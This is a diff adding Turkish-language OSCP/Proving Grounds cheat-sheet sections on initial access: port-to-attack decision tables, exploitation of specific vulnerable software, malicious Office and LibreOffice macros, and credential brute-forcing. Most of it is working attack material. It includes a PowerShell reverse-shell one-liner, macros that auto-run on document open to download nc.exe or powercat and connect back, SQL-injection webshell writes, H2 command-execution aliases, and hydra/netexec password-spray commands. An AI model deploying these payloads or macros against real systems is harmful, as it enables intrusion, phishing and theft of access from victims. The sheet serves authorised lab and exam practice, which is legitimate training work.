@@ -1714,6 +1714,3032 @@ type C:\Users\Administrator\Desktop\proof.txt
 type C:\Users\Administrator\Desktop\root.txt
 ```
 </script>
+  <script type="text/markdown" data-id="fh-method" data-group="foothold" data-title="İlk Erişim Metodolojisi (port → servis → saldırı)" data-difficulty="Ref" data-tags="foothold, nmap, port, enumeration, initial access, servis, karar tablosu" data-summary="nmap sonrasi: hangi port/servis hangi ilk-erisim saldirisina gider — karar tablosu.">
+> info: **Mantik:** Foothold = sifir erisimden ilk shell'e. Akis her zaman ayni: **once tum portlari tara → her acik servisin tam versiyonunu cikar → o servise ozel saldiriyi sec.** Bu blok bir karar tablosudur; sinavda nmap biter bitmez buraya bak, port/servisi tabloda bul, ilgili gruba gec.
+
+## Adım 1 — Tam port taramasi (her zaman -p- ile basla)
+Once hizli bir tarama ile acik portlari bul, sonra sadece o portlara derin tarama yap (zaman kazandirir).
+```bash
+# 1) Tum TCP portlari, hizli (sadece acik portlari listeler)
+nmap -p- --min-rate 5000 -T4 -Pn -oN nmap-allports.txt HEDEF
+
+# 2) Acik portlari degisken yap
+ports=$(grep -oP '^\d+(?=/tcp\s+open)' nmap-allports.txt | paste -sd, -)
+echo $ports
+
+# 3) Sadece acik portlara servis + script + versiyon taramasi
+nmap -p$ports -sCV -Pn -oN nmap-deep.txt HEDEF
+```
+Tek satirda klasik OSCP yaklasimi:
+```bash
+nmap -sCV -p- --min-rate 5000 -T4 -Pn -oN nmap-full.txt HEDEF
+```
+> tip: `-Pn` Windows hedeflerinde sart — guvenlik duvari ICMP ping'i dusurur, `-Pn` olmadan nmap "host down" der ve hicbir sey taramaz.
+
+## Adım 2 — UDP ve vuln scriptleri (paralel calistir)
+TCP taramasi suresince ayri bir terminalde UDP'yi baslat.
+```bash
+# En yaygin UDP servisleri (SNMP 161, NetBIOS 137, etc.)
+sudo nmap -sU --top-ports 50 -Pn -oN nmap-udp.txt HEDEF
+
+# Bilinen acik var mi? (heartbleed, smb-vuln, ms17-010 ...)
+nmap -p$ports --script vuln -Pn -oN nmap-vuln.txt HEDEF
+
+# SMB'ye ozel zafiyet scriptleri
+nmap -p139,445 --script "smb-vuln-*" -Pn HEDEF
+```
+> tip: SINAVDA HER PORTU NOT AL ve PARALEL CALIS. nmap full-port taramasi surerken: UDP tara, gordugun web portuna feroxbuster bas, SMB'ye anonim baglan. Tek bir taramanin bitmesini bekleyip durma — beklerken baska is yap.
+
+## Adım 3 — KARAR TABLOSU: port/servis → ilk hamle
+| Port | Servis | İlk hamle (once sunu dene) |
+|------|--------|-----------------------------|
+| 21 | FTP | Anonim giris (`ftp -A HEDEF`, anonymous/blank), dosya cek/koy. Yazilabilir ise web-root'a shell yukle. Banner → searchsploit. |
+| 22 | SSH | Versiyon banner → searchsploit. Bulunan creds ile dene. Anahtar (id_rsa) bulduysan kullan. Brute yalniz creds varsa. |
+| 23 | Telnet | Banner, default creds. Nadir ama acik metin trafik. |
+| 25/110/143 | SMTP/POP3/IMAP | `smtp-user-enum`, VRFY ile kullanici sayimi. Bulunan mail parolasi ile IMAP giris → ic mail oku (phishing/makro zincirine baglanir). |
+| 53 | DNS | Zone transfer `dig axfr @HEDEF domain`, alt-domain. AD'de DC isareti. |
+| 80/443 | HTTP/S | `whatweb`, `nikto`, dizin brute (feroxbuster/dirb), vhost. CMS tespiti → wpscan/CVE. Bkz **fh-software** + web alt-akis. |
+| 88 | Kerberos | **Active Directory!** DC bu. Bkz **Active Directory** grubu (ad-method, ad-enum). |
+| 111/2049 | RPCbind/NFS | `showmount -e HEDEF`, NFS share mount. |
+| 135 | MSRPC | AD/Windows. `rpcdump`, `impacket-rpcdump`. DCOM. |
+| 139/445 | SMB | Anonim share (`smbclient -N -L //HEDEF/`), null session, enum4linux-ng. ms17-010 (EternalBlue) kontrolu. Bkz **fh-creds-access**. |
+| 161 | SNMP (UDP) | `snmpwalk -v2c -c public HEDEF`, community string. Process/parola sizdirir. |
+| 389/636/3268 | LDAP / Global Catalog | **AD!** Anonim bind ile kullanici/description sizdirma. Bkz **ad-enum-nocreds**. |
+| 1433 | MSSQL | `impacket-mssqlclient`, default/sa creds, `xp_cmdshell`. Bkz **ad-mssql**. |
+| 1521 | Oracle | `odat`, SID brute, default creds. |
+| 2375/2376 | Docker API | Acik daemon → container escape ile host. |
+| 3306 | MySQL/MariaDB | root/blank, default creds. `INTO OUTFILE` ile web-root'a php shell. |
+| 3389 | RDP | Bulunan creds ile `xfreerdp`. NLA bypass yok ama creds reuse icin altin. |
+| 5040 | WPAD/app | Cogunlukla baska bir servis ile birlikte; nmap script ciktisina bak. |
+| 5432 | PostgreSQL | default postgres/postgres, `COPY ... TO PROGRAM` ile RCE. |
+| 5985/5986 | WinRM | Bulunan creds ile `evil-winrm -i HEDEF -u KULLANICI -p PAROLA`. Hash ile PtH. |
+| 6379 | Redis | Auth yoksa: `redis-cli -h HEDEF`, SSH key yazma / module load RCE. |
+| 8080/8443/4443 | Alt web/app | Tomcat/Jenkins/H2/proxy. Ayri whatweb+brute. Bkz **fh-software**. |
+| 8082 | H2 Console | H2 DB web console (Jacko kutusu) → alias ile komut. Bkz **fh-software**. |
+| 9200 | Elasticsearch | Acik API, CVE, veri sizmasi. |
+| 27017 | MongoDB | Auth yoksa `mongo HEDEF`, veri/cred sizmasi. |
+| 3128 | Squid Proxy | Proxy uzerinden ic portlara pivot (`spose.py`, proxychains). Bkz **fh-software**. |
+| Yuksek/custom | Bilinmeyen | `nc HEDEF PORT` ile banner grab → isim+versiyon → `searchsploit`. Cogu PG BOF kutusu boyle (ftp.exe, SimpleFTP, RemoteMouse 1978). |
+
+## Adım 4 — Web servisi alt-akisi (80/443/808x cikinca)
+Web gorur gormez su sirayla calistir:
+```bash
+# Teknoloji parmak izi
+whatweb http://HEDEF/
+curl -sI http://HEDEF/        # Server, X-Powered-By header
+
+# Dizin / dosya brute (en hizli arac)
+feroxbuster -u http://HEDEF/ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,asp,aspx,txt,html
+gobuster dir -u http://HEDEF/ -w /usr/share/wordlists/dirb/common.txt -x php,txt,html
+
+# Zafiyet taramasi
+nikto -h http://HEDEF/
+
+# Sanal host (vhost) — sayfa "domain'e gore" davraniyorsa
+ffuf -u http://HEDEF/ -H "Host: FUZZ.HEDEF.local" -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -fs 0
+```
+Web bulundu → karar:
+- **CMS var mi?** WordPress → `wpscan`, Joomla → `joomscan`, Drupal → droopescan. Bkz **fh-software**.
+- **Login formu var mi?** Once default creds (admin/admin), sonra bulunan creds, en son hydra. Bkz **fh-creds-access**.
+- **Versiyonlu yazilim mi?** (SmarterMail, H2, Argus DVR...) → searchsploit. Bkz **fh-software**.
+- **Upload alani var mi?** Dosya yukleme → webshell/makro. Bkz **fh-web-upload** + **fh-docmacro**.
+- **page=/file= parametresi mi?** LFI/RFI/SQLi dene. Bkz **fh-web-lfi**, **fh-web-sqli**.
+
+> win: Ilk shell hangi servisten gelirse gelsin (anon FTP, deserialization, BOF, makro), foothold tamam demektir; bundan sonrasi privilege escalation grubudur. SmarterMail/EternalBlue/HP Power Manager gibi bazi kutularda shell zaten dogrudan `NT AUTHORITY\SYSTEM` gelir — whoami ile hemen kontrol et.
+</script>
+
+<script type="text/markdown" data-id="fh-software" data-group="foothold" data-title="Zafiyetli Yazılım İstismarı (searchsploit + PG kutuları)" data-difficulty="Ref" data-tags="searchsploit, exploit-db, cve, smartermail, h2 database, hp power manager, argus dvr, squid, wordpress, manageengine, version, rce" data-summary="Versiyon tespiti → searchsploit → calisan exploit. Gercek PG Windows kutularindaki yazilimlar.">
+> info: **Ne zaman:** Bir servisin tam ad+versiyonunu cikardin (ornek: SmarterMail Build 6985, H2 1.4.199, HP Power Manager 4.2). Versiyonlu yazilim = bilinen public exploit demek. Bu blok genel searchsploit akisi + gercek PG Windows kutularindaki yazilimlari kapsar.
+
+## Adım 1 — Tam versiyonu cikar
+```bash
+whatweb http://HEDEF:PORT/
+curl -sI http://HEDEF:PORT/
+nc HEDEF PORT            # raw banner grab (custom/yuksek portlar icin)
+# nmap zaten verir:
+nmap -sCV -p PORT HEDEF  # "product version" alanina bak
+```
+Web arayuzlerinde versiyon cogu zaman: login sayfasi alt bilgisi, `/CHANGELOG`, `/readme.html`, HTTP header'lari, ya da HTML kaynaginda. Mutlaka **tam build/versiyon numarasini** al — yanlis versiyon yanlis exploit demek.
+
+## Adım 2 — searchsploit ile exploit ara
+```bash
+searchsploit smartermail
+searchsploit h2 database
+searchsploit "hp power manager"
+searchsploit -t argus surveillance   # -t sadece basliklarda arar
+
+# Detay oku ve exploit'i calisma dizinine kopyala
+searchsploit -x 49216                 # exploit metnini goster
+searchsploit -m 49216                 # exploit dosyasini buraya kopyala (-m = mirror)
+```
+> tip: searchsploit ID = EDB-ID. CVE numarasi varsa `searchsploit --cve CVE-2019-7214`. Exploit bulamazsan Google: `<yazilim> <versiyon> exploit github` / `poc`.
+
+## Adım 3 — Exploit'i duzenle ve calistir (genel kalip)
+Cogu Python/script exploit'inde su degiskenleri **kendi degerinle** doldur:
+```bash
+# Dosyayi ac, su alanlari bul ve degistir:
+#   RHOST / target / HOST = HEDEF
+#   RPORT / port          = hedef servis portu
+#   LHOST / callback       = KALI (senin IP)
+#   LPORT                  = 4444 (dinleyici portun)
+nano 49216.py
+
+# Reverse shell exploitleri icin once dinleyiciyi ac:
+nc -lvnp 4444
+
+python3 49216.py
+```
+
+## PG Windows kutularindaki gercek yazilimlar
+| Kutu | Yazilim / Port | Zafiyet | Sonuc |
+|------|----------------|---------|-------|
+| Algernon | SmarterMail Build 6985 (9998/17001) | .NET remoting deserialization (CVE-2019-7214, EDB 49216) | Dogrudan SYSTEM |
+| Jacko | H2 Database Console 1.4.199 (8082) | JNI alias ile OS komut | Shell |
+| Kevin | HP Power Manager 4.2 build 7 (80) | CGI buffer overflow (EDB 10099, CVE-2009-2685) | Dogrudan SYSTEM |
+| DVR4 | Argus Surveillance DVR 4.0.0.0 (8080) | Directory traversal (CVE-2022-25012) | Parola/anahtar okuma |
+| Squid | Squid proxy (3128) | Proxy ile ic porta pivot | Ic web app |
+| Shenzi | WordPress (/Shenzi) | Yetkili plugin/theme php shell | Shell |
+| MedJed | XAMPP web app (33033) | SQLi → INTO OUTFILE webshell | Shell |
+| Monster | Monstra CMS 3.0.4 (/blog) | Yetkili tema chunk upload (EDB 52038) | Shell |
+
+### SmarterMail — deserialization RCE (Algernon)
+SmarterMail Build 6985 oncesi, .NET remoting portu (17001) deserialization aciktir.
+```bash
+searchsploit -m 49216
+nano 49216.py
+# HOST = HEDEF ; PORT = 17001 ; LHOST = KALI ; LPORT = 4444
+nc -lvnp 4444
+python3 49216.py
+```
+> win: Shell dogrudan `NT AUTHORITY\SYSTEM` gelir — privilege escalation gerekmez. `whoami` ile dogrula.
+
+### H2 Database Console — JNI ile komut (Jacko)
+Port 8082'de H2 console; varsayilan `sa` / bos parola ile gir. SQL alias tanimlayip OS komutu calistir.
+```sql
+-- H2 console SQL kutusunda:
+CREATE ALIAS SHELLEXEC AS $$ String shellexec(String cmd) throws java.io.IOException {
+  java.util.Scanner s = new java.util.Scanner(Runtime.getRuntime().exec(new String[]{"cmd.exe","/c",cmd}).getInputStream()).useDelimiter("\\A");
+  return s.hasNext() ? s.next() : "";
+} $$;
+CALL SHELLEXEC('whoami');
+```
+Sonra powershell ile nc indirip reverse shell tetikle:
+```sql
+CALL SHELLEXEC('powershell -c "certutil -urlcache -split -f http://KALI/nc.exe C:\Windows\Temp\nc.exe"');
+CALL SHELLEXEC('C:\Windows\Temp\nc.exe -e cmd.exe KALI 4444');
+```
+> tip: Login bos parola ile reddedilirse JDBC URL'i `jdbc:h2:mem:test` gibi yeni bir DB'ye ayarla; H2 yeni DB'yi olusturup giris yaptirir.
+
+### HP Power Manager — buffer overflow (Kevin)
+Port 80, default `admin:admin`. `formExportDataLogs` handler'inda BOF.
+```bash
+searchsploit -m 10099
+# Shellcode'u msfvenom ile uret, exploit icine yapistir (bad char listesine dikkat):
+msfvenom -p windows/shell_reverse_tcp LHOST=KALI LPORT=4444 -b "\x00\x3a\x26\x3f\x25\x23\x20\x0a\x0d\x2f\x2b\x0b\x5c\x3d\x3b\x2c\x2e" -f py
+nc -lvnp 4444
+python2 10099.py
+```
+> win: HP Power Manager servisi SYSTEM kostugundan BOF shell'i dogrudan `NT AUTHORITY\SYSTEM`.
+
+### Argus Surveillance DVR — directory traversal (DVR4)
+Port 8080, CVE-2022-25012. `WEBACCOUNT.CGI` RESULTPAGE parametresinde `../` ile dosya okuma.
+```bash
+# Zayif sifrelenmis admin parolasini iceren ini dosyasini oku:
+curl "http://HEDEF:8080/WEBACCOUNT.CGI?OkBtn=++Ok++&RESULTPAGE=../../../../../../ProgramData/PY_Software/Argus%20Surveillance%20DVR/DVRParams.ini&USEREDIT=...&GROUP=Admin"
+# Ayrica SSH ozel anahtari:
+curl "http://HEDEF:8080/WEBACCOUNT.CGI?...RESULTPAGE=../../../../../../Users/Viewer/.ssh/id_rsa..."
+```
+Cikan parolayi public Python PoC ile coz, sonra Administrator olarak RDP/runas. SSH anahtari ile `ssh -i id_rsa Viewer@HEDEF`.
+
+### Squid proxy — ic porta pivot (Squid)
+Port 3128 Squid; sadece proxy uzerinden gorunen ic web app (8080) var.
+```bash
+# Acik ic portlari proxy uzerinden tara:
+python3 spose.py --proxy http://HEDEF:3128 --target HEDEF
+# proxychains ile o ic porta eris (FoxyProxy de olur):
+echo "http 127.0.0.1 3128" >> /etc/proxychains4.conf   # ya da proxy satiri
+proxychains curl http://HEDEF:8080/
+```
+Ic MySQL'e default root/blank ile gir, `INTO OUTFILE` ile webshell yaz:
+```sql
+SELECT '<?php system($_GET["cmd"]); ?>' INTO OUTFILE 'C:/wamp/www/shell.php';
+```
+
+### WordPress — yetkili php shell (Shenzi)
+```bash
+wpscan --url http://HEDEF/Shenzi/ -e u,vp,vt --api-token YOK_DA_OLUR
+# Creds bulundu (admin:FeltHeadwallWight357) → /wp-admin
+```
+wp-admin'de iki yol: (1) Appearance > Theme Editor ile `header.php` veya `404.php`'ye reverse shell PHP koy, sayfayi ziyaret et. (2) Gecerli plugin ZIP'i (plugin header satirlari sart) icine php shell koyup Plugins > Add New > Upload.
+```bash
+# Hazir php reverse shell:
+cp /usr/share/webshells/php/php-reverse-shell.php shell.php   # IP/PORT duzenle
+```
+
+### CMS/LFI ailesi (MedJed, BoltWire, genel)
+SQLi ile webshell yazma klasik kalibi:
+```sql
+' UNION SELECT ("<?php echo passthru($_GET['cmd']);") INTO OUTFILE 'C:/xampp/htdocs/cmd.php' -- -
+```
+```bash
+# Yazilan webshell uzerinden nc indir ve calistir:
+curl "http://HEDEF:45332/cmd.php?cmd=certutil+-urlcache+-split+-f+http://KALI/nc.exe+C:\Windows\Temp\nc.exe"
+curl "http://HEDEF:45332/cmd.php?cmd=C:\Windows\Temp\nc.exe+-e+cmd.exe+KALI+4444"
+```
+
+### ManageEngine ve genel ipuclari
+ManageEngine urunleri (ADSelfService, ServiceDesk, OpManager) cok sayida public RCE'ye sahiptir:
+```bash
+searchsploit manageengine
+searchsploit -m <ID>
+```
+> tip: Exploit calismadiginda: (1) versiyon birebir esleson, (2) python2 vs python3 farkina dikkat (`2to3`), (3) LHOST/LPORT/RHOST duzenlemeyi unutma, (4) bazi exploit URL path'i sabit yazar — kendi path'inle degistir, (5) bad char listesi olan BOF exploitlerinde shellcode'u o bad char'larla yeniden uret. Emin olmadigin durumda once `searchsploit -x ID` ile exploit'i OKU.
+</script>
+
+<script type="text/markdown" data-id="fh-docmacro" data-group="foothold" data-title="Office/LibreOffice Makro ile Shell (ODT/ODS/DOCM)" data-difficulty="Ref" data-tags="odt, ods, docm, doc, libreoffice, openoffice, macro, vba, makro, phishing, basic, autoopen, document_open, macro_pack" data-summary="ODT/ODS (LibreOffice Basic) ve Word VBA makrosu ile hedefte reverse shell — adim adim, makro kodu dahil.">
+> warn: **Sadece yetkili lab / izinli phishing / OSCP-PG icindir.** Asagidaki teknik, bir kullanicinin actigi dokumanda makro calistirir. Yetkin olmayan sistemlerde kullanma.
+
+> info: **Ne zaman bu senaryo?** Bir help-desk / upload / ozgecmis / fatura uygulamasi dosya (.odt/.ods/.doc/.docm) kabul ediyor ve **karsi tarafta biri onu aciyor** (PG: Craft .odt acar, Hepet .ods acar). Hedefin actigi anda makro tetiklenir ve sana reverse shell gelir.
+
+## Adım 0 — Payload'u hazirla (Kali tarafi)
+Makro icine gomulecek base64 PowerShell reverse shell'i uret. PowerShell `-EncodedCommand` **UTF-16LE** base64 bekler.
+```bash
+# 1) Bir satirlik PowerShell reverse shell yaz, UTF-16LE base64'e cevir:
+KALI=10.10.14.5; PORT=4444
+PS='$c=New-Object System.Net.Sockets.TCPClient("'"$KALI"'",'"$PORT"');$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object System.Text.ASCIIEncoding).GetString($b,0,$i);$sb=(iex $d 2>&1|Out-String);$sb2=$sb+"PS "+(pwd).Path+"> ";$sby=([text.encoding]::ASCII).GetBytes($sb2);$s.Write($sby,0,$sby.Length);$s.Flush()}'
+B64=$(echo -n "$PS" | iconv -t UTF-16LE | base64 -w0)
+echo "$B64"
+# Calistirilacak komut: powershell -nop -w hidden -e <B64>
+
+# 2) Dinleyiciyi ac:
+nc -lvnp 4444
+```
+> tip: Tek satir karmasik geliyorsa, `powercat.ps1` veya `nc.exe`'yi bir HTTP sunucudan indirip calistiran daha kisa bir komut da kullanabilirsin (asagida (D)). Once `python3 -m http.server 80` ile dosyalari serve et.
+
+## (A) LibreOffice ODT/ODS Basic makro (Craft / Hepet)
+Hedef LibreOffice/OpenOffice kullaniyorsa Basic makro yazilir. Makro, dokuman acilinca calisacak sekilde `Open Document` olayina baglanir.
+
+**1. LibreOffice Writer (ODT) ya da Calc (ODS) ac.** `Tools > Macros > Edit Macros` ile Basic IDE'yi ac.
+
+**2. Su Sub'i `Module1` icine yapistir** (base64'u yukaridaki `$B64` ile degistir):
+```vbnet
+Sub OnLoad
+    Shell("powershell.exe -nop -w hidden -e BURAYA_B64_YAPISTIR")
+End Sub
+```
+Alternatif: dogrudan nc indirip calistirma (HTTP sunucundan):
+```vbnet
+Sub OnLoad
+    Shell("cmd.exe /c certutil -urlcache -split -f http://10.10.14.5/nc.exe %TEMP%\nc.exe && %TEMP%\nc.exe -e cmd.exe 10.10.14.5 4444")
+End Sub
+```
+
+**3. Makroyu dokuman acilisina bagla:** `Tools > Customize > Events` sekmesi → `Open Document` olayini sec → `Macro...` ile `OnLoad` Sub'ini ata. **Onemli:** `Save In` alanini **bu dokuman** olarak sec (Module makroyla birlikte dosyaya gomulsun).
+
+**4. Kaydet:** `File > Save As` → tur olarak `.odt` (Writer) veya `.ods` (Calc) sec.
+
+**5. Teslim et:** upload formuna yukle ya da mail at. Hedef acinca `OnLoad` tetiklenir.
+```bash
+# Mail ile teslim (Hepet tarzi):
+sendemail -f attacker@localhost -t mailadmin@localhost -u "Rapor" -m "Ekteki dosyaya bakar misiniz" -a evil.ods -s HEDEF:25
+```
+> warn: Hepet'te VBA/Basic satir basina ~255 karakter limiti vardir. Uzun base64'u parcalara bol ve string olarak birlestir: `cmd = "parca1" & "parca2" & "parca3"` sonra `Shell(cmd)`.
+
+## (B) Word VBA makro (DOCM / DOC)
+Hedef Microsoft Word kullaniyorsa VBA makro. `AutoOpen()` veya `Document_Open()` dokuman acilinca otomatik calisir.
+
+**1. Word'de yeni belge → `Alt+F11` (VBA editoru) → `Insert > Module`** ve sunu yapistir:
+```vbnet
+Sub AutoOpen()
+    MyMacro
+End Sub
+
+Sub Document_Open()
+    MyMacro
+End Sub
+
+Sub MyMacro()
+    Dim cmd As String
+    cmd = "powershell.exe -nop -w hidden -e BURAYA_B64_YAPISTIR"
+    CreateObject("WScript.Shell").Run cmd, 0, False
+End Sub
+```
+**2. Kaydet:** `File > Save As` → tur olarak `Word Macro-Enabled Document (*.docm)`. (`.doc` eski format da makro tasir.)
+
+**3. Teslim et.** Hedef belgeyi acip "Enable Content / Icerigi Etkinlestir" derse makro calisir; `AutoOpen` cogu durumda otomatik tetiklenir.
+> tip: `CreateObject("WScript.Shell").Run cmd, 0, False` — `0` = pencere gizli, `False` = bekleme. Shell() yerine bunu kullan; daha sessiz ve guvenilir.
+
+## (C) macro_pack ile tek satir uretim
+Makroyu elle yazmak yerine `macro_pack` ile otomatik gom (Windows'ta calisir; Wine ile Kali'de de).
+```text
+# Desteklenen formatlari listele:
+macro_pack.exe --listformats
+
+# DOCM uret (payload bir cmd dosyasindan okunur):
+echo powershell.exe -nop -w hidden -e BURAYA_B64 > payload.cmd
+macro_pack.exe -f payload.cmd -o -G evil.docm
+
+# ODT/ODS uretimi de destekli:
+macro_pack.exe -f payload.cmd -o -G evil.odt
+```
+> note: `-o` = obfuscate, `-G` = generate. macro_pack AutoOpen/Document_Open hook'unu otomatik ekler.
+
+## (D) Daha kisa payload: powercat (HTTP'den)
+Base64 ile ugrasmak istemezsen makro sadece sunu calistirsin:
+```vbnet
+Sub OnLoad
+    Shell("powershell.exe -nop -w hidden -c ""IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.5/powercat.ps1');powercat -c 10.10.14.5 -p 4444 -e cmd""")
+End Sub
+```
+Kali tarafi:
+```bash
+# powercat.ps1'i serve et + dinle
+cp /usr/share/powershell-empire/.../powercat.ps1 .   # ya da github'dan al
+python3 -m http.server 80
+nc -lvnp 4444
+```
+
+## Adım son — Shell'i yakala
+```bash
+nc -lvnp 4444
+# ... hedef dosyayi acinca:
+# connect to [10.10.14.5] from (UNKNOWN) [HEDEF] ...
+whoami
+```
+> win: Makro acildiginda nc dinleyicine reverse shell dustu — foothold tamam. Genelde dosyayi acan kullanicinin yetkisindesin (Craft: usandard kullanici, Hepet: ela_arwel). Buradan privilege escalation grubuna gec.
+
+## Sorun Giderme
+- **Makro hic calismadi:** Olay baglamasini unuttun. ODT'de `Tools > Customize > Events > Open Document`, Word'de fonksiyon adi tam olarak `AutoOpen`/`Document_Open` olmali.
+- **Shell aninda kapaniyor:** PowerShell tek-satir reverse shell yaz (yukaridaki tam dongulu surum), `nc -e` her Windows'ta yok — `nc.exe`'yi sen tasi.
+- **255 karakter hatasi (Basic):** Uzun komutu `&` ile parcalara bol.
+- **Mimari uyumsuzlugu:** 64-bit hedefte 32-bit base64 calisir; `powershell.exe` her zaman bulunur, `msfvenom -p windows/...` yerine PowerShell tercih et.
+- **Dosya turu reddediliyor:** upload sadece .odt kabul ediyorsa .docm calismaz — hedefin hangi ofis paketini kullandigina gore (A) veya (B) sec.
+</script>
+
+<script type="text/markdown" data-id="fh-creds-access" data-group="foothold" data-title="İlk Erişim için Kimlik Bilgileri (FTP anon, default, spray)" data-difficulty="Ref" data-tags="ftp anonymous, default credentials, password spray, hydra, crackmapexec, medusa, netexec, reuse, smb, rdp, winrm" data-summary="Anonim FTP (Authby), varsayilan parolalar, servislere spray ve parola tekrari ile ilk erisim.">
+> info: **Ne zaman:** Bir exploit yok ama acik servislerde kimlik dogrulama var. Sira: (1) anonim/bos erisim → (2) varsayilan parolalar → (3) bulunan creds'i her servise dene (REUSE) → (4) en son hedefli spray/brute. Brute en son cunku gurultulu ve lockout riski tasir.
+
+## Adım 1 — Anonim FTP (Authby tarzi)
+```bash
+# Anonim baglan (ftp -A = aktif mod):
+ftp -A HEDEF
+# Kullanici: anonymous   Parola: (bos ya da bir mail)
+# ya da otomatik:
+echo -e "open HEDEF\nuser anonymous anonymous\nls -la\nbye" | ftp -nv
+
+# Tum dosyalari topluca cek:
+wget -m --no-passive ftp://anonymous:anonymous@HEDEF/
+```
+Zayif/bilinen FTP creds (Authby: `offsec:elite`):
+```bash
+ftp HEDEF
+# offsec / elite
+```
+FTP yazilabilir + web-root'a map'li ise (Authby): webshell yukle.
+```bash
+# FTP icinden:
+put simple-backdoor.php           # /usr/share/webshells/php/simple-backdoor.php
+put shell.exe                      # msfvenom -p windows/shell_reverse_tcp -f exe > shell.exe
+# Sonra web tarafindan tetikle:
+curl "http://HEDEF:242/simple-backdoor.php?cmd=C:\path\shell.exe"
+```
+> tip: FTP'ye yazma yetkin var mi anlamak icin kucuk bir test dosyasi `put` etmeyi dene. Yazilabilen dizin bir web dizinine map'liyse (Apache/IIS document root) bu dogrudan RCE'dir.
+
+## Adım 2 — Varsayilan kimlik bilgileri
+Versiyonlu yazilim/login formu gorunce ONCE varsayilanlari dene (hydra'dan once!).
+| Servis/Urun | Varsayilan |
+|-------------|-----------|
+| Genel admin paneli | admin:admin, admin:password, admin:(bos) |
+| MySQL/MariaDB | root:(bos), root:root |
+| MSSQL | sa:(bos), sa:sa |
+| H2 Database | sa:(bos) |
+| Tomcat Manager | tomcat:tomcat, admin:admin |
+| HP Power Manager | admin:admin |
+| PostgreSQL | postgres:postgres |
+| Jenkins | admin:admin |
+```bash
+# Buyuk default-cred listeleri:
+ls /usr/share/seclists/Passwords/Default-Credentials/
+# Urun adiyla ara:
+grep -ri "tomcat" /usr/share/seclists/Passwords/Default-Credentials/
+```
+> tip: Urunu bulduysan Google: `<urun> default credentials`. Cogu PG/HTB kutusu varsayilan ya da cok zayif parola kullanir.
+
+## Adım 3 — hydra / medusa ile hedefli brute
+Brute'u yalnizca makul kullanici adi/wordlist varken kullan (lockout'a dikkat).
+```bash
+# FTP
+hydra -l KULLANICI -P /usr/share/wordlists/rockyou.txt ftp://HEDEF
+# SSH
+hydra -L users.txt -P rockyou.txt ssh://HEDEF -t 4
+# RDP (yavas tut!)
+hydra -l Administrator -P pass.txt rdp://HEDEF
+# SMB
+hydra -L users.txt -P pass.txt smb://HEDEF
+# HTTP POST login formu (F= basarisizlik dizgisi):
+hydra -l admin -P rockyou.txt HEDEF http-post-form "/login.php:user=^USER^&pass=^PASS^:F=Invalid"
+# medusa esdegeri:
+medusa -h HEDEF -u admin -P rockyou.txt -M http -m FORM:"/login:user=^USER^&pass=^PASS^:Invalid"
+```
+> warn: HTTP form brute'ta `F=` (failure) dizgisini dogru ver, yoksa hydra her satiri "basarili" sanar. Once tarayicidan yanlis parola gir, hata mesajini kopyala.
+
+## Adım 4 — crackmapexec / netexec (cok servisli login testi)
+`nxc` (netexec, eski adi crackmapexec) bir cred'i bir anda cok hedefte/servise dener.
+```bash
+# SMB login dogrula (bulunan cred):
+nxc smb HEDEF -u KULLANICI -p PAROLA
+# Cred kombinasyonlarini dene, ilk basaridan SONRA da devam et:
+nxc smb HEDEF -u users.txt -p pass.txt --continue-on-success
+# Hash ile (Pass-the-Hash):
+nxc smb HEDEF -u KULLANICI -H NTLM_HASH
+
+# WinRM (basariliysa Pwn3d! = evil-winrm calisir):
+nxc winrm HEDEF -u KULLANICI -p PAROLA
+# RDP / MSSQL / SSH / LDAP / FTP de desteklenir:
+nxc rdp   HEDEF -u KULLANICI -p PAROLA
+nxc mssql HEDEF -u sa -p PAROLA --local-auth
+nxc ssh   HEDEF -u KULLANICI -p PAROLA
+```
+> tip: `nxc smb ... --continue-on-success` ile bir parolayi kullanici listesinin tamamina dener; password spray'in en hizli yolu. `Pwn3d!` ciktisi = o servise admin erisim.
+
+## Adım 5 — KIMLIK BILGISI YENIDEN KULLANIMI (REUSE) — en onemli adim
+Bir yerde bir parola buldun (FTP, config dosyasi, description alani, recentservers.xml...). **Onu HER servise ve HER kullaniciya dene.** PG kutularinin cogu parola tekrarina dayanir.
+```bash
+# Bulunan cred'i tum servislere ayni anda sina:
+CRED_U=L.Livingstone; CRED_P='HotelCalifornia194!'
+nxc smb   HEDEF -u "$CRED_U" -p "$CRED_P"
+nxc winrm HEDEF -u "$CRED_U" -p "$CRED_P"
+nxc rdp   HEDEF -u "$CRED_U" -p "$CRED_P"
+nxc ssh   HEDEF -u "$CRED_U" -p "$CRED_P"
+
+# Erisim ornekleri:
+evil-winrm -i HEDEF -u "$CRED_U" -p "$CRED_P"
+xfreerdp /v:HEDEF /u:"$CRED_U" /p:"$CRED_P" +clipboard /dynamic-resolution
+ssh "$CRED_U"@HEDEF
+```
+Gizli yerlerde parola bulundugu klasik kaynaklar:
+| Kaynak | Komut/yol |
+|--------|-----------|
+| Config dosyalari | `config.inc.php`, `web.config`, `wp-config.php` |
+| AD description alani | `ldapsearch ... \| grep description` |
+| recentservers.xml (Mice) | base64 parola |
+| PSReadline gecmisi (Sams) | `%APPDATA%\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt` |
+| SNMP | `snmpwalk` ciktisi |
+| passwords.txt SMB share (Shenzi) | `smbclient -N //HEDEF/Shenzi` |
+> note: base64 parola gorursen: `echo BASE64 | base64 -d`. Hash gorursen `hashcat`/`john` ile kir ya da dogrudan Pass-the-Hash dene.
+
+## Adım 6 — Anonim/null SMB ve share avı
+```bash
+# Null session ile share listele:
+smbclient -N -L //HEDEF/
+nxc smb HEDEF -u '' -p '' --shares
+nxc smb HEDEF -u 'guest' -p '' --shares
+enum4linux-ng -A HEDEF
+# Okunabilir share'a baglan:
+smbclient -N //HEDEF/SHARE_ADI
+# > get passwords.txt   (Shenzi tarzi)
+```
+
+> win: Bulunan bir cred WinRM'de `Pwn3d!` verdi ya da `evil-winrm`/`xfreerdp`/`ssh` ile oturum acildi — foothold tamam. Eger cred dogrudan Administrator/SYSTEM ise tebrikler; degilse privilege escalation grubuna gec.
+
+## Lockout ve gurultu uyarisi
+- **AD ortaminda spray = lockout riski.** Domain lockout politikasini once oku: `nxc smb HEDEF -u KULLANICI -p PAROLA --pass-pol`. Genelde 3-5 yanlis denemede hesap kilitlenir.
